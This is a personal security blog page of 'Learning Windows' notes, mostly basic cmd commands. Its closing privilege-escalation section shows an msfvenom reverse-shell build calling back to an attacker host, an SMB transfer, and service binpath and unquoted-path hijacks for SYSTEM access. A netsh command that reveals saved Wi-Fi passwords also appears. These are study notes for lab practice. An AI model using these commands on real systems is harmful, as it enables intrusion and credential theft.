@@ -1,0 +1,2303 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>root💀senseicat:~#</title>
+  <meta name="description" content="Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.">
+  <meta name="theme-color" content="#e8f2fb">
+  <script>
+    (function () {
+      try {
+        var pref = localStorage.getItem("sensei-theme-v2");
+        if (pref === "dark") document.documentElement.classList.add("dark");
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23f25022' d='M2 5.5l9-1.3v7.3H2z'/%3E%3Cpath fill='%237fba00' d='M12.5 4l9.5-1.4v8.9h-9.5z'/%3E%3Cpath fill='%2300a4ef' d='M2 11.9h9v7.4l-9-1.3z'/%3E%3Cpath fill='%23ffb900' d='M12.5 11.9H22v8.9l-9.5-1.5z'/%3E%3C/svg%3E">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600;700&family=Zen+Kaku+Gothic+New:wght@400;500;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/assets/css/w7.css?v=2026-12-21b">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body class="window-open win-max">
+
+  <!-- Shared icon sprite -->
+  <svg class="sprite" aria-hidden="true" focusable="false">
+    <defs>
+      <linearGradient id="lg-folder" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffedb0"/><stop offset=".45" stop-color="#ffd257"/><stop offset="1" stop-color="#f0a21c"/>
+      </linearGradient>
+      <linearGradient id="lg-doc" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#ffffff"/><stop offset="1" stop-color="#dceaf7"/>
+      </linearGradient>
+      <linearGradient id="lg-pdf" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f06a5e"/><stop offset="1" stop-color="#c0271b"/>
+      </linearGradient>
+      <linearGradient id="lg-bin" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#eaf8ff" stop-opacity=".95"/><stop offset="1" stop-color="#9cc7e6" stop-opacity=".8"/>
+      </linearGradient>
+      <linearGradient id="lg-star" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffe89a"/><stop offset="1" stop-color="#e8a900"/>
+      </linearGradient>
+      <linearGradient id="lg-metal" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f7fafc"/><stop offset=".38" stop-color="#c3d1dc"/><stop offset=".56" stop-color="#91a5b5"/><stop offset="1" stop-color="#61788a"/>
+      </linearGradient>
+    </defs>
+
+    <symbol id="i-win" viewBox="0 0 24 24">
+      <path fill="#f25022" d="M2 5.6l9-1.35v7.25H2z"/>
+      <path fill="#7fba00" d="M12.6 4.05L22 2.6v8.9h-9.4z"/>
+      <path fill="#00a4ef" d="M2 12.1h9v7.25l-9-1.35z"/>
+      <path fill="#ffb900" d="M12.6 12.1H22v8.9l-9.4-1.45z"/>
+    </symbol>
+
+    <symbol id="i-folder" viewBox="0 0 48 48">
+      <path d="M4 11h14.5l4 5H44a2.5 2.5 0 0 1 2.5 2.5V21H4z" fill="#dfa017"/>
+      <path d="M3 17.5h44.5a2 2 0 0 1 2 2v20a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3z" fill="url(#lg-folder)" stroke="#c98b12" stroke-width=".8"/>
+      <path d="M3 18h46.5v5.5H3z" fill="#fff" opacity=".28"/>
+    </symbol>
+
+    <symbol id="i-doc" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="url(#lg-doc)" stroke="#8fb4d4"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#b9d6ec" stroke="#8fb4d4"/>
+      <g fill="#5b9fd8"><rect x="14" y="20" width="20" height="2.6" rx="1.3"/><rect x="14" y="26" width="20" height="2.6" rx="1.3"/><rect x="14" y="32" width="13" height="2.6" rx="1.3"/></g>
+    </symbol>
+
+    <symbol id="i-pdf" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="#fff" stroke="#b9c8d5"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#dbe7f1" stroke="#b9c8d5"/>
+      <rect x="11" y="22" width="26" height="13" rx="2" fill="url(#lg-pdf)"/>
+      <text x="24" y="32" text-anchor="middle" font-family="Segoe UI, Arial, sans-serif" font-size="9" font-weight="700" fill="#fff">PDF</text>
+    </symbol>
+
+    <symbol id="i-bin" viewBox="0 0 48 48">
+      <path d="M13 17h22l-2 25a3 3 0 0 1-3 2.6H18a3 3 0 0 1-3-2.6z" fill="url(#lg-bin)" stroke="#7caacb"/>
+      <path d="M18 20v19M24 20v19M30 20v19" stroke="#4f88b3" stroke-width="1.6" opacity=".7"/>
+      <path d="M10 12h28v5H10z" fill="#dff0fb" stroke="#7caacb"/>
+      <path d="M19 12l3-5h4l3 5" fill="none" stroke="#7caacb" stroke-width="2"/>
+      <path d="M12 15h24v2H12z" fill="#fff" opacity=".5"/>
+    </symbol>
+
+    <symbol id="i-star" viewBox="0 0 24 24">
+      <path d="M12 2.6l2.9 5.9 6.5.9-4.7 4.6 1.1 6.5-5.8-3.1-5.8 3.1 1.1-6.5L2.6 9.4l6.5-.9z" fill="url(#lg-star)" stroke="#c99700" stroke-width=".7"/>
+    </symbol>
+
+    <symbol id="i-globe" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="9" fill="#cfe9ff" stroke="#2f7fc4" stroke-width="1.6"/>
+      <path d="M3.5 9.5h17M3.5 14.5h17M12 3c-2.6 2.4-4 5.6-4 9s1.4 6.6 4 9c2.6-2.4 4-5.6 4-9s-1.4-6.6-4-9z" fill="none" stroke="#2f7fc4" stroke-width="1.4"/>
+    </symbol>
+
+    <symbol id="i-shield" viewBox="0 0 24 24">
+      <path d="M12 2.2l8 3v6.2c0 5-3.3 8.9-8 10.4-4.7-1.5-8-5.4-8-10.4V5.2z" fill="#dcefff" stroke="#2f7fc4" stroke-width="1.5"/>
+      <path d="M8.2 12.2l2.6 2.6 5-5.2" fill="none" stroke="#1c6db3" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+    <symbol id="i-term" viewBox="0 0 24 24">
+      <rect x="2" y="4" width="20" height="16" rx="2" fill="#16202b" stroke="#5d7b93"/>
+      <path d="M6 9l3.4 3L6 15" fill="none" stroke="#7fd27f" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
+      <path d="M12 15.5h6" stroke="#dfeaf3" stroke-width="1.6" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-github" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M12 .3a12 12 0 0 0-3.8 23.4c.6.1.8-.3.8-.6v-2.2c-3.3.7-4-1.6-4-1.6-.6-1.4-1.4-1.8-1.4-1.8-1.1-.7.1-.7.1-.7 1.2.1 1.8 1.2 1.8 1.2 1.1 1.8 2.8 1.3 3.5 1 .1-.8.4-1.3.8-1.6-2.7-.3-5.5-1.3-5.5-5.9 0-1.3.5-2.4 1.2-3.2-.1-.3-.5-1.5.1-3.2 0 0 1-.3 3.3 1.2a11.5 11.5 0 0 1 6 0C17.3 4.6 18.3 5 18.3 5c.6 1.7.2 2.9.1 3.2.8.8 1.2 1.9 1.2 3.2 0 4.6-2.8 5.6-5.5 5.9.4.4.8 1.1.8 2.2v3.3c0 .3.2.7.8.6A12 12 0 0 0 12 .3z"/>
+    </symbol>
+
+    <symbol id="i-x" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M18.9 1.2h3.7l-8.1 9.2 9.5 12.6h-7.4l-5.8-7.6-6.6 7.6H.5l8.6-9.8L0 1.2h7.6l5.2 6.9zm-1.3 19.6h2L6.5 3.3H4.3z"/>
+    </symbol>
+
+    <symbol id="i-net" viewBox="0 0 24 24">
+      <rect x="3" y="13" width="3.4" height="7" rx="1" fill="currentColor"/>
+      <rect x="8.7" y="9.5" width="3.4" height="10.5" rx="1" fill="currentColor"/>
+      <rect x="14.4" y="6" width="3.4" height="14" rx="1" fill="currentColor"/>
+      <rect x="20" y="2.5" width="3.4" height="17.5" rx="1" fill="currentColor" opacity=".35"/>
+    </symbol>
+
+    <symbol id="i-vol" viewBox="0 0 24 24">
+      <path d="M3 9.2h3.6L12 4.6v14.8L6.6 14.8H3z" fill="currentColor"/>
+      <path d="M15 8.6a5 5 0 0 1 0 6.8M17.8 6a8.7 8.7 0 0 1 0 12" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-power" viewBox="0 0 24 24">
+      <path d="M12 3v8" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+      <path d="M6.4 6.2a8 8 0 1 0 11.2 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-info" viewBox="0 0 48 48">
+      <circle cx="24" cy="24" r="20" fill="#dff0ff" stroke="#3c8fd1" stroke-width="2"/>
+      <circle cx="24" cy="15" r="3" fill="#1b5f9e"/>
+      <rect x="21" y="21" width="6" height="16" rx="3" fill="#1b5f9e"/>
+    </symbol>
+
+    <symbol id="i-chev" viewBox="0 0 16 16">
+      <path d="M6 3.5L10.5 8 6 12.5" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+
+    <symbol id="i-cat" viewBox="0 0 48 48">
+      <path d="M10.5 19.5L14 6.5l9 6h2l9-6 3.5 13c4.5 5 4.5 13-.5 18-4 4-9.5 6-13 6s-9-2-13-6c-5-5-5-13-.5-18z" fill="#26384a"/>
+      <path d="M17 27h3.2M27.8 27H31" stroke="#bfe7ff" stroke-width="2.4" stroke-linecap="round"/>
+      <path d="M22.4 33h3.2L24 35z" fill="#f0a24a"/>
+      <path d="M13 30l-5.5-1.5M13 34l-5.5 1M35 30l5.5-1.5M35 34l5.5 1" stroke="#8aa3b8" stroke-width="1.3" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-headband" viewBox="0 0 48 48">
+      <path d="M15 31l-7 13 9.5-3.5 3.5 6.5 5.5-13z" fill="#294052" stroke="#1a2c3a"/>
+      <path d="M34 31l7 13-9.5-3.5-3.5 6.5-5.5-13z" fill="#203444" stroke="#1a2c3a"/>
+      <rect x="4" y="16" width="40" height="16" rx="4" fill="url(#lg-metal)" stroke="#4e6475" stroke-width="1.2"/>
+      <rect x="6" y="18" width="36" height="4.5" rx="2" fill="#fff" opacity=".38"/>
+      <path d="M24 36c-6.6 0-11.2-4.4-11.2-10.2S17.4 15.6 24 15.6s11.2 4.4 11.2 10.2S30.6 36 24 36zm0-3.2c4.6 0 8-3.1 8-7S28.6 18.8 24 18.8s-8 3.1-8 7 3.4 7 8 7z" fill="#334a5b" transform="translate(0 1.2)"/>
+      <path d="M24 33.6c-4.9 0-8.8-3.5-8.8-8s3.9-8 8.8-8 8.8 3.5 8.8 8-3.9 8-8.8 8zm0-3c3.5 0 6-2.2 6-5s-2.5-5-6-5-6 2.2-6 5 2.5 5 6 5z" fill="none"/>
+      <circle cx="24" cy="25.6" r="2.4" fill="#334a5b"/>
+    </symbol>
+
+    <symbol id="i-shuriken" viewBox="0 0 24 24">
+      <path d="M12 1.2l2.5 8.3 8.3 2.5-8.3 2.5L12 22.8l-2.5-8.3L1.2 12l8.3-2.5z" fill="currentColor"/>
+      <circle cx="12" cy="12" r="2.1" fill="#0b1a26"/>
+    </symbol>
+
+    <symbol id="i-moon" viewBox="0 0 24 24">
+      <path d="M20.4 14.8A8.8 8.8 0 0 1 9.2 3.6a9 9 0 1 0 11.2 11.2z" fill="currentColor"/>
+    </symbol>
+
+    <symbol id="i-sun" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="4.1" fill="currentColor"/>
+      <g stroke="currentColor" stroke-width="1.7" stroke-linecap="round">
+        <path d="M12 2.2v2.3M12 19.5v2.3M2.2 12h2.3M19.5 12h2.3M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+      </g>
+    </symbol>
+  </svg>
+
+  <div class="wallpaper" aria-hidden="true">
+    <span class="sun"></span>
+    <span class="glow g1"></span>
+    <span class="glow g2"></span>
+    <span class="glow g3"></span>
+    <span class="hill"></span>
+  </div>
+
+  <div class="desktop">
+    <div class="desktop-icons" aria-label="Desktop shortcuts">
+      <a class="dicon" href="/">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg>
+        <span>My Blog</span>
+      </a>
+      <a class="dicon" href="/#notes">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg>
+        <span>Notes</span>
+      </a>
+      <a class="dicon" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-pdf"/></svg>
+        <span>Resume.pdf</span>
+      </a>
+      <button class="dicon" type="button" data-toast="Recycle Bin is empty. Your exploits are safe.">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-bin"/></svg>
+        <span>Recycle Bin</span>
+      </button>
+    </div>
+
+    <div class="workspace">
+      <main class="window" id="win" data-state="open">
+        <header class="titlebar" id="titlebar" title="Double-click to maximize">
+          <span class="tb-icon"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+          <span class="tb-title">File Explorer</span>
+          <span class="tb-sub">&mdash; Learning Windows</span>
+          <div class="window-controls">
+            <button class="wc" type="button" id="btnMin" aria-label="Minimize"><span class="g-min"></span></button>
+            <button class="wc" type="button" id="btnMax" aria-label="Restore down"><span class="g-max"></span></button>
+            <button class="wc wc-close" type="button" id="btnClose" aria-label="Close"><span class="g-close"></span></button>
+          </div>
+        </header>
+
+        <div class="window-frame">
+
+          <div class="explorer">
+            <aside class="sidebar" aria-label="Blog navigation">
+              <h2 class="side-head"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg> Favorites </h2>
+              <a class="side-link" href="/">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Home
+              </a>
+              <a class="side-link" href="/#notes">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Notes
+              </a>
+              <a class="side-link" href="/#articles">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Articles
+              </a>
+              <a class="side-link" href="/#tryhackme">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> TryHackMe
+              </a>
+              <a class="side-link" href="/#hack-the-box">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Hack The Box
+              </a>
+              <a class="side-link" href="/#proving-grounds">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Proving Grounds
+              </a>
+              <a class="side-link" href="/#vulnhub">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> VulnHub
+              </a>
+
+            </aside>
+
+            <section class="content" id="content">
+              
+              <a class="backhome" href="/"><span class="bh-arrow" aria-hidden="true">&larr;</span> Back to Home <span class="bh-jp" lang="ja">ホームへ戻る</span></a>
+              
+              
+              
+              
+              <hr>
+<h3 id="learning-windows">Learning Windows</h3>
+<hr>
+<h3 id="javac">Javac</h3>
+<ul>
+<li><code>javac &lt;file.java&gt;</code> to compile a java file</li>
+<li><code>java &lt;file.java&gt;</code> to run the file</li>
+</ul>
+<h3 id="displaying-file-contents">Displaying file contents</h3>
+<p>Use:</p>
+<ul>
+<li><code>more &lt;file name&gt;</code></li>
+<li><code>type &lt;file name&gt;</code></li>
+</ul>
+<h3 id="exit-a-terminal-with">Exit a terminal with</h3>
+<ul>
+<li><code>exit</code></li>
+</ul>
+<table>
+<thead>
+<tr>
+<th><strong>Commands</strong></th>
+<th><strong>syntax</strong></th>
+<th><strong>Actions</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>dir</td>
+<td><code>dir</code></td>
+<td>List a directory</td>
+</tr>
+<tr>
+<td>cd</td>
+<td><code>cd &lt;directory</code></td>
+<td>Change directory</td>
+</tr>
+<tr>
+<td>cd ..</td>
+<td><code>cd ..</code></td>
+<td>Move up a directory</td>
+</tr>
+<tr>
+<td>move</td>
+<td><code>move file file</code></td>
+<td>Move a file</td>
+</tr>
+<tr>
+<td>copy</td>
+<td><code>copy file file</code></td>
+<td>Copy a file</td>
+</tr>
+<tr>
+<td>del</td>
+<td><code>del &lt;file name&gt;</code></td>
+<td>Delete a file</td>
+</tr>
+<tr>
+<td>mkdir</td>
+<td><code>mkdir &lt;directoryname&gt;</code></td>
+<td>Make a directory</td>
+</tr>
+</tbody>
+</table>
+<h3 id="redirecting-output">Redirecting output</h3>
+<ul>
+<li>Use <code>&gt;</code> and <code>&lt;</code>, Linux logic appplies to it,the same with  piping <code>|</code></li>
+</ul>
+<h3 id="running-a-cmd-shell-as-admin">Running a cmd shell as admin</h3>
+<ul>
+<li><code>powershell start cmd  -v runAs</code></li>
+</ul>
+<h3 id="checking-list-of-drivers">Checking list of drivers</h3>
+<ul>
+<li><code>driverquery</code></li>
+</ul>
+<h3 id="show-your-pc-s-details">Show your PC's details</h3>
+<ul>
+<li><code>systeminfo</code></li>
+</ul>
+<h3 id="environmental-variables">Environmental Variables</h3>
+<ul>
+<li><code>set</code></li>
+</ul>
+<h3 id="prompt">Prompt</h3>
+<ul>
+<li>To change your default text</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/2ee8b3d5-2f3a-47dd-aa3e-0e18548b41d8" alt="image"></p>
+<ul>
+<li>use <code>prompt &lt;what you want to do&gt; $G</code></li>
+<li>To revert, use <code>prompt</code></li>
+</ul>
+<h3 id="to-copy-to-clipboard">To copy to clipboard</h3>
+<ul>
+<li>Just pipe the output of a file to clip e.g <code>dir | clip</code></li>
+</ul>
+<h3 id="listing-files-and-their-extensions">Listing files and their extensions</h3>
+<ul>
+<li>Use <code>assoc</code></li>
+</ul>
+<h3 id="changing-your-cmd-title-window">Changing your cmd title window</h3>
+<ul>
+<li>Use <code>title cmdbaby</code></li>
+</ul>
+<h3 id="comparing-2-files">Comparing 2 files</h3>
+<ul>
+<li>Use <code>fc &lt;file1&gt; &lt;file2&gt;</code></li>
+</ul>
+<h3 id="using-cipher">Using <code>cipher</code></h3>
+<ul>
+<li>
+<p>On a PC, deleted files remain accessible to you and other users. So, technically, they are not deleted under the hood.</p>
+<p><code>cipher</code></p>
+</li>
+</ul>
+<h3 id="checking-open-ports-ip-and-states">Checking open ports, ip and states</h3>
+<ul>
+<li>Use <code>netstat -an</code></li>
+</ul>
+<h3 id="shutdown-a-system">shutdown a system</h3>
+<ul>
+<li>Use <code>shutdown</code></li>
+<li><code>shutdown /r</code> will restart a system</li>
+</ul>
+<h3 id="clear-a-system-shell">Clear a system shell</h3>
+<ul>
+<li>Use <code>cls</code></li>
+</ul>
+<h3 id="exit-cmd">Exit cmd</h3>
+<ul>
+<li>Use <code>cmd</code></li>
+</ul>
+<h3 id="rename-a-file">Rename a file</h3>
+<ul>
+<li>use <code>ren &lt;filename1&gt; &lt;filename2&gt;</code></li>
+</ul>
+<h3 id="creating-a-file">Creating a file</h3>
+<ul>
+<li>use <code>echo &lt;words&gt; &gt; filename.txt</code></li>
+</ul>
+<h3 id="use-help-to-show-a-guide-on-list">Use <code>-help</code> to show a guide on  list</h3>
+<ul>
+<li><code>powercfg -help</code></li>
+</ul>
+<h3 id="to-run-the-deployment-image-service-management-tool">To run the Deployment Image Service Management Tool</h3>
+<ul>
+<li>Use <code>dism</code></li>
+</ul>
+<h3 id="show-the-serial-number-and-label-info-of-the-current-drive">Show the Serial Number and Label Info of the Current Drive</h3>
+<ul>
+<li>Use <code>vol</code></li>
+</ul>
+<h3 id="pinging-an-address">Pinging an address</h3>
+<ul>
+<li>Use <code>ping &lt;addr&gt;</code></li>
+</ul>
+<h3 id="changing-the-terminal-s-color">Changing the terminal's color</h3>
+<ul>
+<li>Use <code>color attr</code> to check a color's index</li>
+<li>use <code>color &lt;number&gt;</code> to change color</li>
+</ul>
+<h3 id="checking-a-wifi-s-password">Checking a wifi's password</h3>
+<ul>
+<li>Use <code>netsh wlan show profiles</code> to check wifis previously connected to</li>
+<li>Then,<code>netsh wlan show profiles name=&quot;&lt;wifi's name&gt;&quot; key=clear</code></li>
+</ul>
+<h3 id="using-ipconfig-to-check-the-machine-s-ip-address">Using <code>ipconfig</code> to check the machine's ip address</h3>
+<ul>
+<li>run <code>ipconfig</code></li>
+<li>This command also has extensions such as <code>ipconfig /release</code>, <code>ipconfig /renew</code>, and <code>ipconfig /flushdns</code> which you can use to troubleshoot issues with internet connections</li>
+</ul>
+<h3 id="system-file-checker-sfc">System file checker <code>sfc</code></h3>
+<ul>
+<li>Use <code>sfc /scannow</code> to check for corrupt files and repair them</li>
+</ul>
+<h3 id="powercfg"><code>Powercfg</code></h3>
+<p>You can use this command with its several extensions to show information about the power state of your PC.</p>
+<ul>
+<li><code>powercfg /energy</code> to generate a battery health report</li>
+</ul>
+<h3 id="starting-a-web-address">Starting a web address</h3>
+<ul>
+<li>use <code>start &lt;web addr&gt;</code></li>
+</ul>
+<h3 id="showing-the-tree-of-the-current-directory">Showing the tree of the current directory</h3>
+<ul>
+<li>Use <code>tree</code></li>
+</ul>
+<h3 id="os-version">Os version</h3>
+<ul>
+<li>Use <code>ver</code></li>
+</ul>
+<h3 id="show-open-programs">Show open programs</h3>
+<ul>
+<li>Use <code>tasklist</code></li>
+</ul>
+<h3 id="killing-open-programs">Killing open programs</h3>
+<ul>
+<li>use <code>taskkill /IM &quot;&lt;program&gt;&quot; /F</code> to kill a program</li>
+</ul>
+<h3 id="showing-date-time">Showing date, time</h3>
+<ul>
+<li>Use <code>date</code> to show data</li>
+<li>Use <code>time</code> to show time</li>
+</ul>
+<h3 id="using-findstr-to-find-a-word-in-files">Using findstr to find a word in files</h3>
+<ul>
+<li>Use `findstr /S /C:&quot;[word]&quot; *.[filetype]</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/56c6792e-a0e0-48aa-846f-8dd1ccc9a2a3" alt="image"></p>
+<hr>
+<h3 id="references">REFERENCES:</h3>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://www.freecodecamp.org/news/command-line-commands-cli-tutorial/">Freecode camp</a></li>
+</ul>
+<hr>
+<h3 id="understanding-windows">Understanding Windows</h3>
+<h3 id="connecting-to-a-remote-desktop-protocol-use-remmina-on-linux">COnnecting to a remote desktop protocol, use <code>remmina</code> on linux</h3>
+<p><img src="https://github.com/user-attachments/assets/914044ec-5759-49a0-b26e-7d81e24b40a6" alt="image"></p>
+<ul>
+<li>Enter ip</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/a27b0ae2-64e2-4b51-8e7e-a5cd2e56ecca" alt="image"></p>
+<ul>
+<li>Enter credentials</li>
+</ul>
+<h3 id="troubleshooting-with-msconfig">Troubleshooting with Msconfig</h3>
+<p>The System Configuration utility (MSConfig) is for advanced troubleshooting, and its main purpose is to help diagnose startup issues.</p>
+<ul>
+<li>Use <code>windowskey + r</code> ,type <code>msconfig</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/a6c81d7d-cdd4-422e-82e5-7316071f1650" alt="image"></p>
+<ul>
+<li>Type <code>taskmgr to run the </code>task manager` get programs and background processes</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/83bd7c79-4909-4ce4-bb70-c6648443f897" alt="image"></p>
+<h3 id="computer-management">Computer management</h3>
+<p>The Computer Management (compmgmt) utility has three primary sections: System Tools, Storage, and Services and Applications.</p>
+<ul>
+<li>Type <code>compmgmt.msc</code> in the <code>windowskey + r</code> dialog box</li>
+<li>The task scheduler is used to enable tasks at startup</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/0ab80421-0ccf-447d-a983-26205b412b12" alt="image"></p>
+<ul>
+<li>Event viewer allows us to acccess logs of events hat occurred while using the system</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/b9a71b7f-e8df-4a18-a720-3bd51621324c" alt="image"></p>
+<ul>
+<li>Shared folders shows shares or folders that users can have access to</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/67f17e12-3223-4885-8eb2-418dc68a9eaa" alt="image"></p>
+<ul>
+<li>Checking <code>Local Users and Groups</code>, use <code>lusrmgr.msc</code> or check here</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/851f4af3-f32e-4f55-a017-26b326299fa8" alt="image"></p>
+<ul>
+<li>Monitoring performance, use <code>perfmon.exe</code> or check</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/38a00f65-1080-421b-b9f5-b62de196e0ed" alt="image"></p>
+<h3 id="system-information">System Information</h3>
+<ul>
+<li>
+<p>Windows includes a tool called Microsoft System Information (Msinfo32.exe).  This tool gathers information about your computer and displays a comprehensive view of your hardware, system components, and software environment, which you can use to diagnose computer issues</p>
+</li>
+<li>
+<p>The system information tab contains the <code>Environmental variables</code>.Environment variables store information about the operating system environment. This information includes details such as the operating system path, the number of processors used by the operating system, and the location of temporary folders.The environment variables store data that is used by the operating system and other programs. For example, the WINDIR environment variable contains the location of the Windows installation directory. Programs can query the value of this variable to determine where Windows operating system files are located.</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5a841594-c065-4572-b54f-fd69176ceda1" alt="image"></p>
+<h3 id="monitoring-resource">Monitoring Resource</h3>
+<ul>
+<li>The application  is known as <code>Resource Monitor</code> and the executable is <code>resmon.exe</code>.Resource Monitor displays per-process and aggregate CPU, memory, disk, and network usage information, in addition to providing details about which processes are using individual file handles and modules. Advanced filtering allows users to isolate the data related to one or more processes (either applications or services), start, stop, pause, and resume services, and close unresponsive applications from the user interface. It also includes a process analysis feature that can help identify deadlocked processes and file locking conflicts so that the user can attempt to resolve the conflict instead of closing an application and potentially losing data</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/0752dccc-96d7-43f1-afb0-fefa3aca77c4" alt="image"></p>
+<h3 id="registry-editor-regedit-exe">Registry Editor [regedit.exe]</h3>
+<p>It is an hierarchical database used to store information necessary to configure the system for one or more users, applications, and hardware devices.</p>
+<ul>
+<li>
+<p>One way to use regedit is <code>regedit</code> or <code>regedt32</code>.</p>
+<p><img src="https://github.com/user-attachments/assets/12c25d18-9c07-453e-af44-40c365808f5e" alt="image"></p>
+</li>
+</ul>
+<h3 id="windows-privesc">Windows Privesc</h3>
+<ul>
+<li>
+<p>Connecting to rdps with <code>xfreerdp</code></p>
+<pre><code>xfreerdp /u:&lt;user&gt; /p:&lt;password&gt; /cert:ignore /v:&lt;host&gt;
+</code></pre>
+</li>
+</ul>
+<h3 id="generating-and-sending-revshells">Generating and sending  revshells</h3>
+<ul>
+<li>
+<p>Generating a windows reverse shell executable</p>
+<pre><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=&lt;your ip&gt; LPORT=&lt;listening port&gt; -f exe -o saucy.exe
+</code></pre>
+</li>
+<li>
+<p>Setting up an smb server with python impacket</p>
+<pre><code>python3 /usr/share/doc/python3-impacket/examples/smbserver.py kali .
+</code></pre>
+</li>
+<li>
+<p>Copy to the machine</p>
+<pre><code>copy \\&lt;your ip&gt;\kali\&lt;filename&gt; &lt;folder to send to&gt;
+</code></pre>
+</li>
+</ul>
+<h3 id="abusing-user-s-permissions">Abusing User's permissions</h3>
+<ul>
+<li>
+<p>To check a user's permission,use <code>accesschk.exe</code></p>
+<pre><code>accesschk.exe /accepteula -uwcqv user &lt;service&gt;
+</code></pre>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/4b9a5bc3-af80-4f15-b6be-82f5b9be749c" alt="image"></p>
+<ul>
+<li>
+<p>Check if a binary runs with SYSTEM privileges</p>
+<pre><code>sc qc [service name]
+</code></pre>
+</li>
+<li>
+<p>Modify the config path to our reverseshell's path</p>
+<pre><code>sc config [service name] binpath=&quot;\&quot;&lt;reverseshell path&gt;\&quot;&quot;
+</code></pre>
+</li>
+<li>
+<p>Then net start <code>service name</code> to trigger it</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/1fa7dbed-e1de-4aa8-9bdb-44ded59ec6a2" alt="image"></p>
+<h3 id="unquoted-path-services">Unquoted path services</h3>
+<ul>
+<li>Exploiting services with unquoted paths</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5115d234-5fe0-4daf-af3a-756660097559" alt="image"></p>
+<ul>
+<li>
+<p>Use <code>accesschk /accepteula -uwdq &quot;[service name]&quot;</code> to check for the user privileges</p>
+<p><img src="https://github.com/user-attachments/assets/866a466f-3d86-4399-bb13-8087489395e6" alt="image"></p>
+</li>
+<li>
+<p>Copy to the directory and rename with <code>Common.exe</code></p>
+<pre><code>copy C:\PrivEsc\reverse.exe &quot;C:\Program Files\Unquoted Path Service\Common.exe&quot;
+</code></pre>
+</li>
+<li>
+<p>use <code>net start [service}</code> to start shell.</p>
+</li>
+</ul>
